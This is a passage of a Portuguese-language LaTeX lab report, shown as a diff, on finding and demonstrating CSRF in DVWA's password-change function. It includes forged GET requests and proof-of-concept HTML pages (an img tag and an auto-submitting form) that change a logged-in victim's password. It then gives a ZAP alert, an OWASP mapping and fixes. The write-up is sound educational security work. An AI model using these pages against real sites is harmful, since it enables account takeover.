+    \item confirmação da nova senha.
+\end{itemize}
+
+Os parâmetros envolvidos, em uma instalação vulnerável típica do DVWA, podem ser
+representados da seguinte maneira:
+
+\begin{verbatim}
+password_new
+password_conf
+Change
+\end{verbatim}
+
+Uma requisição legítima pode assumir formato semelhante a:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/csrf/
+    ?password_new=NovaSenha123
+    &password_conf=NovaSenha123
+    &Change=Change HTTP/1.1
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+Os elementos identificados são apresentados na
+Tabela~\ref{tab:funcionalidades-csrf}.
+
+\begin{table}[H]
+\centering
+\caption{Funcionalidades sensíveis analisadas para CSRF}
+\label{tab:funcionalidades-csrf}
+\begin{tabular}{|p{3.5cm}|p{3cm}|p{6.5cm}|}
+\hline
+
+\textbf{Funcionalidade} &
+\textbf{Parâmetro} &
+\textbf{Descrição} \\ \hline
+
+Alteração de senha &
+\texttt{password\_new} &
+Define uma nova senha para a conta autenticada. \\ \hline
+
+Confirmação de senha &
+\texttt{password\_conf} &
+Confirma o valor informado como nova senha. \\ \hline
+
+Envio da alteração &
+\texttt{Change} &
+Executa a operação de alteração da senha. \\ \hline
+
+\end{tabular}
+\end{table}
+
+A alteração de senha foi classificada como uma ação sensível, pois modifica
+diretamente uma credencial associada à conta do usuário.
+
+Em uma aplicação real, uma exploração bem-sucedida dessa funcionalidade poderia
+resultar em perda de controle da conta caso a vítima fosse induzida a executar uma
+requisição criada por um atacante.
+
+
+% ============================================================
+% analise_protecao_csrf.txt
+% ============================================================
+
+\subsection{\texttt{analise\_protecao\_csrf.txt}}
+
+\subsubsection{Análise da Requisição Legítima}
+
+Após identificar a funcionalidade de alteração de senha, realizou-se a inspeção
+da requisição HTTP gerada pela aplicação.
+
+Em um cenário vulnerável do DVWA configurado com segurança baixa, uma requisição
+pode apresentar:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/csrf/
+?password_new=NovaSenha123
+&password_conf=NovaSenha123
+&Change=Change HTTP/1.1
+
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+Observou-se que a autorização da requisição depende principalmente do cookie de
+sessão:
+
+\begin{verbatim}
+PHPSESSID=[SESSAO]
+\end{verbatim}
+
+Não foi identificado, nesse cenário, um parâmetro adicional aleatório e associado
+à sessão com função de token anti-CSRF.
+
+Um formulário protegido poderia apresentar, por exemplo:
+
+\begin{verbatim}
+<input type="hidden"
+       name="csrf_token"
+       value="a8d31f3c1e7b...">
+\end{verbatim}
+
+E a requisição correspondente poderia exigir:
+
+\begin{verbatim}
+csrf_token=a8d31f3c1e7b...
+\end{verbatim}
+
+No cenário analisado, esse tipo de valor não estava presente na requisição
+vulnerável.
+
+
+% ------------------------------------------------------------
+% CRITÉRIOS DE PROTEÇÃO
+% ------------------------------------------------------------
+
+\subsubsection{Mecanismos de Proteção Avaliados}
+
+Foram considerados os seguintes mecanismos durante a análise:
+
+\begin{table}[H]
+\centering
+\caption{Mecanismos avaliados para prevenção de CSRF}
+\label{tab:mecanismos-csrf}
+\begin{tabular}{|p{4cm}|p{3cm}|p{6cm}|}
+\hline
+
+\textbf{Mecanismo} &
+\textbf{Condição analisada} &
+\textbf{Interpretação} \\ \hline
+
+Token anti-CSRF &
+Ausente no cenário vulnerável &
+A requisição não depende de um valor imprevisível vinculado à sessão. \\ \hline
+
+Sessão autenticada &
+Presente &
+O servidor utiliza o cookie para identificar o usuário. \\ \hline
+
+Confirmação da senha atual &
+Ausente &
+A operação pode ser realizada sem reconfirmar a credencial atual. \\ \hline
+
+Validação de origem &
+Não utilizada como principal proteção &
+Não foi observada uma defesa robusta baseada em origem da requisição. \\ \hline
+
+SameSite Cookie &
+Dependente da configuração &
+Pode reduzir determinados cenários de CSRF, mas não deve substituir um token
+anti-CSRF em operações sensíveis. \\ \hline
+
+\end{tabular}
+\end{table}
+
+O ponto central da análise foi que a posse da sessão autenticada pelo navegador
+era suficiente para que a aplicação processasse a alteração.
+
+Isso cria uma condição em que uma requisição originada externamente pode ser
+associada automaticamente à sessão já existente da vítima.
+
+
+% ------------------------------------------------------------
+% EXPLICAÇÃO DO FLUXO
+% ------------------------------------------------------------
+
+\subsubsection{Fluxo da Vulnerabilidade}
+
+A condição vulnerável pode ser representada por:
+
+\begin{center}
+\textbf{Vítima autenticada}
+$\longrightarrow$
+\textbf{Navegador mantém cookie}
+$\longrightarrow$
+\textbf{Página externa gera requisição}
+$\longrightarrow$
+\textbf{Cookie acompanha a requisição}
+$\longrightarrow$
+\textbf{Servidor aceita a ação}
+\end{center}
+
+A aplicação não precisa conhecer a origem visual da interação realizada pelo
+usuário caso nenhum mecanismo adicional de validação seja aplicado.
+
+
+% ============================================================
+% csrf_manual.txt
+% ============================================================
+
+\subsection{\texttt{csrf\_manual.txt}}
+
+\subsubsection{Construção da Requisição Forjada}
+
+Após identificar a ausência de um mecanismo anti-CSRF adequado, foi construída
+uma prova de conceito destinada a reproduzir a requisição de alteração de senha.
+
+Uma URL equivalente à operação legítima pode ser representada por:
+
+\begin{verbatim}
+http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/
+?password_new=TesteCSRF123
+&password_conf=TesteCSRF123
+&Change=Change
+\end{verbatim}
+
+A solicitação correspondente seria:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/csrf/
+?password_new=TesteCSRF123
+&password_conf=TesteCSRF123
+&Change=Change HTTP/1.1
+
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+O navegador da vítima, caso já estivesse autenticado no DVWA, poderia anexar
+automaticamente o cookie de sessão correspondente ao domínio.
+
+
+% ------------------------------------------------------------
+% POC HTML
+% ------------------------------------------------------------
+
+\subsubsection{Prova de Conceito em HTML}
+
+Para demonstrar o comportamento de forma controlada, foi construído um documento
+HTML simples contendo uma requisição direcionada ao endpoint vulnerável.
+
+Uma prova de conceito pode assumir o seguinte formato:
+
+\begin{verbatim}
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Teste CSRF</title>
+</head>
+<body>
+
+<img src="http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/
+?password_new=TesteCSRF123
+&password_conf=TesteCSRF123
+&Change=Change">
+
+</body>
+</html>
+\end{verbatim}
+
+Nesse cenário, a tag:
+
+\begin{verbatim}
+<img src="...">
+\end{verbatim}
+
+faz com que o navegador tente carregar automaticamente o recurso indicado pelo
+atributo \texttt{src}.
+
+Como o endpoint vulnerável utiliza uma requisição \texttt{GET} para uma operação
+capaz de alterar estado, a solicitação pode ser executada apenas pelo carregamento
+do documento.
+
+
+% ------------------------------------------------------------
+% FORM ALTERNATIVO
+% ------------------------------------------------------------
+
+\subsubsection{Representação Alternativa com Formulário}
+
+Uma representação equivalente também pode ser construída utilizando um formulário:
+
+\begin{verbatim}
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF PoC</title>
+</head>
+<body>
+
+<form action="http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/"
+      method="GET">
+
+    <input type="hidden"
+           name="password_new"
+           value="TesteCSRF123">
+
+    <input type="hidden"
+           name="password_conf"
+           value="TesteCSRF123">
+
+    <input type="hidden"
+           name="Change"
+           value="Change">
+
+    <input type="submit"
+           value="Executar teste">
+</form>
+
+</body>
+</html>
+\end{verbatim}
+
+Nesse caso, os valores enviados são controlados externamente, enquanto a
+autenticação continua dependendo da sessão existente no navegador.
+
+
+% ------------------------------------------------------------
+% AUTOMATIC SUBMIT
+% ------------------------------------------------------------
+
+\subsubsection{Envio Automático para Demonstração}
+
+Em um laboratório controlado, a submissão pode ainda ser automatizada:
+
+\begin{verbatim}
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF PoC</title>
+</head>
+
+<body onload="document.forms[0].submit()">
+
+<form action="http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/"
+      method="GET">
+
+    <input type="hidden"
+           name="password_new"
+           value="TesteCSRF123">
+
+    <input type="hidden"
+           name="password_conf"
+           value="TesteCSRF123">
+
+    <input type="hidden"
+           name="Change"
+           value="Change">
+
+</form>
+
+</body>
+</html>
+\end{verbatim}
+
+O trecho:
+
+\begin{verbatim}
+onload="document.forms[0].submit()"
+\end{verbatim}
+
+faz com que a requisição seja submetida automaticamente quando a página de prova
+de conceito é carregada.
+
+
+% ------------------------------------------------------------
+% RESULTADO
+% ------------------------------------------------------------
+
+\subsubsection{Resultado do Teste Manual}
+
+Quando o navegador utilizado no experimento permanece autenticado no DVWA e a
+requisição forjada é aceita pelo servidor, a aplicação pode retornar uma mensagem
+semelhante a:
+
+\begin{verbatim}
+Password Changed.
+\end{verbatim}
+
+Esse comportamento indica que a operação foi realizada sem que a solicitação
+dependesse de um token exclusivo gerado pela aplicação.
+
+A sequência observada pode ser resumida por:
+
+\begin{enumerate}
+    \item o usuário autentica-se no DVWA;
+    \item o navegador armazena o cookie de sessão;
+    \item uma página de prova de conceito é acessada;
+    \item a página gera uma requisição contra o endpoint vulnerável;
+    \item o navegador associa a sessão ao domínio correspondente;
+    \item o servidor processa a solicitação;
+    \item a senha é alterada no ambiente de laboratório.
+\end{enumerate}
+
+
+% ------------------------------------------------------------
+% EVIDÊNCIA
+% ------------------------------------------------------------
+
+\subsubsection{Evidência da Vulnerabilidade}
+
+A evidência considerada para confirmar o comportamento consiste na associação de
+três elementos:
+
+\begin{itemize}
+    \item ausência de token anti-CSRF na requisição;
+    \item execução da ação sensível por uma requisição produzida externamente;
+    \item alteração efetiva do estado da conta autenticada.
+\end{itemize}
+
+A comparação entre o comportamento esperado e o comportamento vulnerável é
+apresentada na Tabela~\ref{tab:csrf-comparacao}.
+
+\begin{table}[H]
+\centering
+\caption{Comparação entre fluxo protegido e fluxo vulnerável}
+\label{tab:csrf-comparacao}
+\begin{tabular}{|p{4cm}|p{4cm}|p{5cm}|}
+\hline
+
+\textbf{Característica} &
+\textbf{Fluxo protegido} &
+\textbf{Fluxo vulnerável} \\ \hline
+
+Sessão autenticada &
+Necessária &
+Necessária \\ \hline
+
+Token anti-CSRF &
+Obrigatório &
+Ausente \\ \hline
+
+Origem externa &
+Requisição rejeitada &
+Pode ser processada \\ \hline
+
+Alteração de estado &
+Somente após validação adicional &
+Realizada com base na sessão existente \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ============================================================
+% csrf_zap.txt
+% ============================================================
+
+\subsection{\texttt{csrf\_zap.txt}}
+
+\subsubsection{Validação utilizando OWASP ZAP}
+
+Após a execução manual, o OWASP ZAP foi utilizado como ferramenta complementar de
+análise.
+
+Durante a navegação autenticada, o tráfego relacionado à funcionalidade sensível
+foi encaminhado pelo proxy para que as requisições e respostas pudessem ser
+inspecionadas.
+
+O ZAP pode identificar situações relacionadas à ausência de mecanismos anti-CSRF
+por meio de alertas relacionados à inexistência de tokens em formulários ou
+requisições relevantes.
+
+Uma saída conceitualmente semelhante pode ser registrada como:
+
+\begin{verbatim}
+Alert:
+Absence of Anti-CSRF Tokens
+
+Risk:
+Medium
+
+Confidence:
+Low / Medium
+
+URL:
+http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/
+
+Method:
+GET
+
+Parameter:
+password_new
+password_conf
+Change
+
+Evidence:
+No known Anti-CSRF token was found in the request.
+\end{verbatim}
+
+A nomenclatura, severidade e confiança podem variar conforme a versão do ZAP,
+as regras habilitadas e a forma como o crawler ou scanner acessa a aplicação.
+
+
+% ------------------------------------------------------------
+% VERBOSE DO ALERTA
+% ------------------------------------------------------------
+
+\subsubsection{Interpretação do Alerta}
+
+A informação:
+
+\begin{verbatim}
+Absence of Anti-CSRF Tokens
+\end{verbatim}
+
+indica que a ferramenta não identificou, na requisição analisada, um parâmetro
+reconhecido como mecanismo anti-CSRF.
+
+Um alerta dessa natureza deve ser interpretado juntamente com o contexto da
+funcionalidade.
+
+Apenas a ausência do token não é suficiente para confirmar, isoladamente, uma
+exploração de CSRF.
+
+Para confirmar a vulnerabilidade, é necessário verificar:
+
+\begin{enumerate}
+    \item se a funcionalidade modifica estado;
+    \item se a vítima precisa estar autenticada;
+    \item se o navegador envia automaticamente algum mecanismo de autenticação;
+    \item se a requisição pode ser construída externamente;
+    \item se não existe validação equivalente suficiente;
+    \item se a ação é efetivamente executada.
+\end{enumerate}
+
+No laboratório, a análise manual complementou o resultado automatizado ao
+demonstrar que a ausência do token estava associada a uma operação sensível capaz
+de ser reproduzida externamente.
+
+
+% ------------------------------------------------------------
+% REQUISIÇÃO NO HISTORY
+% ------------------------------------------------------------
+
+\subsubsection{Evidência no Histórico do ZAP}
+
+O histórico HTTP do ZAP pode apresentar uma requisição semelhante a:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/csrf/
+?password_new=TesteCSRF123
+&password_conf=TesteCSRF123
+&Change=Change HTTP/1.1
+
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Referer: http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/
+Connection: keep-alive
+\end{verbatim}
+
+Durante a análise, não foi observado um parâmetro do tipo:
+
+\begin{verbatim}
+csrf_token=[VALOR_ALEATORIO]
+\end{verbatim}
+
+associado à operação sensível.
+
+O resultado automatizado foi, portanto, correlacionado à evidência obtida
+manualmente.
+
+
+% ------------------------------------------------------------
+% CORRELAÇÃO
+% ------------------------------------------------------------
+
+\subsubsection{Correlação entre Teste Manual e OWASP ZAP}
+
+\begin{table}[H]
+\centering
+\caption{Correlação entre análise manual e OWASP ZAP}
+\begin{tabular}{|p{4cm}|p{4.5cm}|p{4.5cm}|}
+\hline
+
+\textbf{Característica} &
+\textbf{Teste manual} &
+\textbf{OWASP ZAP} \\ \hline
+
+Funcionalidade &
+Alteração de senha &
+Alteração de senha \\ \hline
+
+Token anti-CSRF &
+Ausente &
+Não identificado \\ \hline
+
+Validação &
+Requisição forjada executada &
+Alerta automatizado relacionado à ausência de token \\ \hline
+
+Evidência &
+Alteração efetiva da senha &
+Requisição sem token reconhecido \\ \hline
+
+Conclusão &
+Comportamento compatível com CSRF &
+Resultado complementar ao teste manual \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ============================================================
+% owasp_csrf.txt
+% ============================================================
+
+\subsection{\texttt{owasp\_csrf.txt}}
+
+\subsubsection{Correlação com OWASP Top 10 -- 2021}
+
+Na edição de 2013 do OWASP Top 10, Cross-Site Request Forgery aparecia como uma
+categoria própria.
+
+Entretanto, no \textbf{OWASP Top 10 -- 2021}, CSRF não possui uma categoria
+individual.
+
+O comportamento pode ser relacionado principalmente a falhas de projeto e de
+implementação dos mecanismos de proteção da aplicação, sendo particularmente
+compatível com:
+
+\begin{center}
+\fbox{
+    \parbox{0.80\textwidth}{
+        \centering
+        \textbf{A04:2021 -- Insecure Design}
+    }
+}
+\end{center}
+
+Essa categoria contempla situações nas quais controles necessários para impedir
+cenários de abuso não foram adequadamente projetados ou implementados.
+
+No cenário analisado, a aplicação permite uma alteração de credencial sem exigir
+um valor imprevisível associado à sessão e destinado especificamente a comprovar
+a legitimidade da solicitação.
+
+
+% ------------------------------------------------------------
+% IMPORTANTE SOBRE A CORRELAÇÃO
+% ------------------------------------------------------------
+
+\subsubsection{Interpretação da Classificação}
+
+É importante destacar que a correlação de CSRF com o OWASP Top 10 -- 2021 não é
+tão direta quanto ocorre com SQL Injection e XSS em \textbf{A03:2021 -- Injection}.
+
+O CSRF deixou de ser apresentado como categoria independente no Top 10 de 2021.
+
+Dessa forma, no presente relatório, o achado foi associado a
+\textbf{A04:2021 -- Insecure Design} devido à ausência de um controle adequado
+contra requisições forjadas em uma funcionalidade sensível.
+
+A falha observada pode ser representada como:
+
+\begin{center}
+\textbf{Operação sensível}
+$\longrightarrow$
+\textbf{Sessão autenticada}
+$\longrightarrow$
+\textbf{Ausência de validação anti-CSRF}
+$\longrightarrow$
+\textbf{Requisição externa aceita}
+\end{center}
+
+
+% ------------------------------------------------------------
+% CAUSA
+% ------------------------------------------------------------
+
+\subsubsection{Causa Técnica}
+
+A causa principal observada no laboratório foi a confiança excessiva na existência
+da sessão autenticada como requisito suficiente para autorizar a alteração de
+estado.
+
+Em uma implementação vulnerável, o servidor pode realizar lógica semelhante a:
+
+\begin{verbatim}
+if (user_is_authenticated()) {
+
+    $new_password = $_GET['password_new'];
+    $confirm      = $_GET['password_conf'];
+
+    if ($new_password == $confirm) {
+        change_password($new_password);
+    }
+}
+\end{verbatim}
+
+Nesse exemplo, a aplicação confirma apenas:
+
+\begin{itemize}
+    \item existência da sessão;
+    \item igualdade entre nova senha e confirmação.
+\end{itemize}
+
+Entretanto, não existe uma validação equivalente a:
+
+\begin{verbatim}
+if (!valid_csrf_token($_POST['csrf_token'])) {
+    reject_request();
+}
+\end{verbatim}
+
+Dessa forma, não há garantia suficiente de que a solicitação tenha sido iniciada
+pela interface legítima da aplicação.
+
+
+% ------------------------------------------------------------
+% PROTEÇÃO
+% ------------------------------------------------------------
+
+\subsubsection{Recomendações de Correção}
+
+A principal recomendação é a utilização de tokens anti-CSRF imprevisíveis,
+associados à sessão do usuário.
+
+Um formulário protegido poderia conter:
+
+\begin{verbatim}
+<form method="POST" action="/change-password">
+
+    <input type="hidden"
+           name="csrf_token"
+           value="[TOKEN_ALEATORIO_DA_SESSAO]">
+
+    <input type="password"
+           name="password_new">
+
+    <input type="password"
+           name="password_conf">
+
+    <button type="submit">
+        Alterar senha
+    </button>
+
+</form>
+\end{verbatim}
+
+No servidor, esse valor deve ser validado antes da execução da operação:
+
+\begin{verbatim}
+if (!hash_equals(
+        $_SESSION['csrf_token'],
+        $_POST['csrf_token']
+    )) {
+
+    http_response_code(403);
+    exit;
+}
+\end{verbatim}
+
+Caso o token seja ausente ou inválido, a aplicação deve rejeitar a solicitação.
+
+
+% ------------------------------------------------------------
+% TOKEN
+% ------------------------------------------------------------
+
+\subsubsection{Características Esperadas de um Token Anti-CSRF}
+
+Um token adequado deve possuir características como:
+
+\begin{itemize}
+    \item imprevisibilidade;
+    \item associação à sessão autenticada;
+    \item geração por fonte criptograficamente segura;
+    \item validação no lado servidor;
+    \item ausência de dependência de dados controláveis pelo atacante;
+    \item transmissão por meio de canal protegido.
+\end{itemize}
+
+Um exemplo conceitual de geração seria:
+
+\begin{verbatim}
+$_SESSION['csrf_token'] =
+    bin2hex(random_bytes(32));
+\end{verbatim}
+
+A validação deve ocorrer antes de qualquer alteração de estado.
+
+
+% ------------------------------------------------------------
+% MÉTODO HTTP
+% ------------------------------------------------------------
+
+\subsubsection{Uso Adequado dos Métodos HTTP}
+
+Outro problema observado no cenário vulnerável é a utilização de:
+
+\begin{verbatim}
+GET
+\end{verbatim}
+
+para uma operação que modifica a senha do usuário.
+
+Requisições \texttt{GET} devem ser utilizadas prioritariamente para recuperação
+de recursos e não para ações que alterem estado.
+
+Uma implementação mais apropriada utilizaria:
+
+\begin{verbatim}
+POST /change-password HTTP/1.1
+\end{verbatim}
+
+Entretanto, a simples substituição de \texttt{GET} por \texttt{POST} não corrige
+uma vulnerabilidade CSRF.
+
+Por exemplo:
+
+\begin{verbatim}
+POST /change-password HTTP/1.1
+Host: exemplo.local
+Cookie: session=abc123
+Content-Type: application/x-www-form-urlencoded
+
+password_new=NovaSenha&
+password_conf=NovaSenha
+\end{verbatim}
+
+continua potencialmente vulnerável caso nenhum mecanismo anti-CSRF seja exigido.
+
+
+% ------------------------------------------------------------
+% SAMESITE
+% ------------------------------------------------------------
+
+\subsubsection{Cookies SameSite}
+
+Outra camada de defesa consiste na utilização do atributo:
+
+\begin{verbatim}
+SameSite
+\end{verbatim}
+
+em cookies de sessão.
+
+Exemplos:
+
+\begin{verbatim}
+Set-Cookie: session=abc123; SameSite=Lax
+\end{verbatim}
+
+ou:
+
+\begin{verbatim}
+Set-Cookie: session=abc123; SameSite=Strict
+\end{verbatim}
+
+A configuração \texttt{SameSite} pode restringir o envio de cookies em determinados
+contextos entre sites.
+
+Entretanto, recomenda-se utilizá-la como mecanismo de defesa em profundidade,
+e não como substituto universal de tokens anti-CSRF.
+
+
+% ------------------------------------------------------------
+% DEFESAS COMPLEMENTARES
+% ------------------------------------------------------------
+
+\subsubsection{Defesas Complementares}
+
+Além do token anti-CSRF, recomenda-se:
+
+\begin{itemize}
+    \item utilizar \texttt{POST} para operações que alterem estado;
+    \item configurar adequadamente cookies com \texttt{SameSite};
+    \item verificar cabeçalhos \texttt{Origin} quando aplicável;
+    \item verificar \texttt{Referer} como mecanismo complementar;
+    \item exigir reautenticação em operações altamente sensíveis;
+    \item solicitar a senha atual durante alterações críticas de credencial;
+    \item utilizar frameworks que forneçam proteção CSRF nativa;
+    \item evitar operações sensíveis acionáveis por simples acesso a URLs.
+\end{itemize}
+
+
+% ------------------------------------------------------------
+% TABELA CLASSIFICAÇÃO
+% ------------------------------------------------------------
+
+\subsubsection{Classificação Final}
+
+\begin{table}[H]
+\centering
+\caption{Correlação da vulnerabilidade CSRF com OWASP Top 10}
+\label{tab:owasp-csrf}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Característica} & \textbf{Classificação} \\ \hline
+
+Vulnerabilidade &
+Cross-Site Request Forgery (CSRF) \\ \hline
+
+Funcionalidade afetada &
+Alteração da senha do usuário autenticado \\ \hline
+
+Mecanismo ausente &
+Token anti-CSRF adequado \\ \hline
+
+Método HTTP observado &
+\texttt{GET} no cenário vulnerável do laboratório \\ \hline
+
+Validação manual &
+Requisição forjada capaz de reproduzir a operação sensível \\ \hline
+
+Validação automatizada &
+Correlação com alerta do OWASP ZAP relacionado à ausência de proteção anti-CSRF
+\\ \hline
+
+OWASP Top 10 -- 2021 &
+A04:2021 -- Insecure Design \\ \hline
+
+Aplicação &
+Damn Vulnerable Web Application (DVWA) \\ \hline
+
+Ambiente &
+Laboratório controlado e autorizado \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ============================================================
+% flag_atividade4.txt
+% ============================================================
+
+\subsection{\texttt{flag\_atividade4.txt}}
+
+Após a identificação da funcionalidade sensível, análise dos mecanismos de
+proteção, reprodução manual da requisição, validação complementar por meio do ZAP
+e correlação com o OWASP Top 10, foi registrada a flag exigida pela atividade.
+
+\begin{center}
+\fbox{
+    \parbox{0.88\textwidth}{
+        \centering
+        \texttt{Vulnerabilidade CSRF identificada e documentada}
+    }
+}
+\end{center}
+
+
+% ============================================================
+% SÍNTESE
+% ============================================================
+
+\subsection{Síntese dos Resultados da Atividade 4}
+
+A atividade permitiu demonstrar o funcionamento de uma vulnerabilidade de
+Cross-Site Request Forgery em uma funcionalidade autenticada capaz de alterar o
+estado da aplicação.
+
+No módulo analisado do DVWA, a alteração de senha foi utilizada como operação
+sensível.
+
+A requisição dependia da existência de uma sessão autenticada, porém, no cenário
+vulnerável avaliado, não exigia um token anti-CSRF associado à sessão para
+comprovar que a solicitação havia sido originada de uma interface legítima.
+
+Essa condição permitiu construir uma requisição equivalente externamente e
+demonstrar o fluxo característico de CSRF:
+
+\begin{center}
+\textbf{Sessão válida}
+$\longrightarrow$
+\textbf{Requisição externa}
+$\longrightarrow$
+\textbf{Autenticação automática pelo cookie}
+$\longrightarrow$
+\textbf{Operação executada}
+\end{center}
+
+Os resultados podem ser sintetizados conforme a
+Tabela~\ref{tab:sintese-csrf}.
+
+\begin{table}[H]
+\centering
+\caption{Síntese dos resultados da análise de CSRF}
+\label{tab:sintese-csrf}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Etapa} & \textbf{Resultado} \\ \hline
+
+Funcionalidade identificada &
+Alteração da senha do usuário autenticado. \\ \hline
+
+Parâmetros principais &
+\texttt{password\_new}, \texttt{password\_conf} e \texttt{Change}. \\ \hline
+
+Proteção analisada &
+Ausência de token anti-CSRF no cenário vulnerável. \\ \hline
+
+Teste manual &
+Construção de requisição externa reproduzindo a operação sensível. \\ \hline
+
+Prova de conceito &
+Documento HTML contendo parâmetros controlados e requisição para o endpoint
+vulnerável. \\ \hline
+
+Evidência &
+Processamento da operação utilizando a sessão autenticada existente. \\ \hline
+
+Validação ZAP &
+Correlação com alerta relacionado à ausência de token anti-CSRF. \\ \hline
+
+OWASP Top 10 -- 2021 &
+A04:2021 -- Insecure Design. \\ \hline
+
+Principal mitigação &
+Token anti-CSRF validado no servidor, associado a controles complementares.
+\\ \hline
+
+\end{tabular}
+\end{table}
+
+A análise demonstrou também que uma ferramenta automatizada não deve ser utilizada
+isoladamente para confirmar CSRF. O alerta produzido pelo scanner indica uma
+condição potencialmente insegura, mas a confirmação exige compreender a
+funcionalidade, o mecanismo de autenticação e a possibilidade real de reproduzir
+a operação a partir de outro contexto.
+
+A execução manual permitiu demonstrar essa relação ao reproduzir a requisição
+sensível em uma prova de conceito controlada, enquanto o OWASP ZAP forneceu uma
+evidência automatizada complementar.
+
+Por fim, concluiu-se que a prevenção adequada de CSRF depende da validação da
+legitimidade de cada requisição capaz de alterar estado. Para isso, destacam-se
+tokens anti-CSRF imprevisíveis, métodos HTTP adequados, cookies com configuração
+\texttt{SameSite}, validação de origem e mecanismos adicionais de confirmação para
+operações críticas.
+
+\section*{Conclusão (Resumo Final)}
+
+O trabalho permitiu aplicar, em ambiente controlado utilizando o \textbf{DVWA},
+diferentes técnicas de análise de segurança em aplicações web. Foram realizadas
+varreduras automatizadas com o \textbf{OWASP ZAP} e testes práticos envolvendo
+\textbf{Cross-Site Scripting (XSS)}, \textbf{SQL Injection} e
+\textbf{Cross-Site Request Forgery (CSRF)}, utilizando também ferramentas como
+\textbf{Burp Suite} e \textbf{sqlmap} para validação dos resultados.
+
+As atividades demonstraram a importância de combinar ferramentas automatizadas
+com testes manuais, permitindo confirmar vulnerabilidades, analisar evidências e
+identificar possíveis falsos positivos. Por fim, a correlação dos achados com o
+\textbf{OWASP Top 10 -- 2021} possibilitou relacionar os testes realizados às
+principais categorias de riscos de segurança em aplicações web.
+
+
+\end{document}
